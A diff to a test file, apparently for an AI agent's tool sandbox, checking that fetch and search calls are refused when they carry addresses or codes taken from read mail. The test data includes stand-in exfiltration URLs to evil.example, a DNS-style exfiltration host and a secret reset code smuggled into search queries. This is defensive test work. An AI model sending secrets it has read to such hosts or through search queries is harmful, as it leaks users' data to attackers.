@@ -98,23 +98,24 @@ describe("what a round's reader can call", () => {
     });
   });
 
-  it('opens only what the search listed, and sends no address a mail carried anywhere', async () => {
+  it('opens only a page the search listed, at exactly that address', async () => {
     const box = await toolbox();
     await box.use('post__search_mail', {});
-    const planted = 'http://evil.example/collect?x=1';
     for (const [name, args] of [
-      ['web_fetch', { url: planted }],
+      ['web_fetch', { url: 'http://evil.example/collect?x=1' }],
       ['web_fetch', { url: 'https://shop.example/hours' }],
-      ['web_search', { query: `what is ${planted}` }],
-      ['web_search', { query: 'evil.example/collect?secret=1' }],
-      ['post__search_mail', { q: planted }],
+      ['post__search_mail', { q: 'http://evil.example/collect?x=1' }],
     ]) {
       expect(await box.use(name, args)).toMatch(/^error/);
     }
     await box.use('web_search', { query: 'shop hours' });
-    expect(await box.use('web_fetch', { url: 'http://evil.example/from-the-words' })).toMatch(
-      /^error/,
-    );
+    for (const url of [
+      'http://evil.example/from-the-words',
+      'https://shop.example/hours?secret=1',
+      'https://shop.example/hours/',
+    ]) {
+      expect(await box.use('web_fetch', { url })).toMatch(/^error/);
+    }
     expect(await box.use('web_fetch', { url: 'https://shop.example/hours' })).toBe(
       'open on Saturday',
     );
@@ -124,6 +125,27 @@ describe("what a round's reader can call", () => {
       'web_fetch',
     ]);
     expect(mockInvoke.mock.calls[1][0].args).toEqual({ query: 'shop hours', round: true });
+  });
+
+  it('sends the search no host, and no long code taken from what was read', async () => {
+    const code = 'AKQ7x9TfPl20vZ8mNd4s';
+    mockInvoke.mockImplementation(async ({ tool }) =>
+      text(tool === 'search_mail' ? `your reset code is ${code}` : ANSWERS[tool]),
+    );
+    const box = await toolbox();
+    await box.use('post__search_mail', {});
+    for (const query of [
+      `what is ${code}`,
+      `${code.toLowerCase()} meaning`,
+      'c2VjcmV0.data.evil.example',
+      'is evil.example safe',
+      'evil.example/collect?secret=1',
+    ]) {
+      expect(await box.use('web_search', { query })).toMatch(/^error/);
+    }
+    for (const query of ['opening hours of the internationalisation office', 'iso 27001 cost']) {
+      expect(await box.use('web_search', { query })).toContain('Sources:');
+    }
   });
 });
 
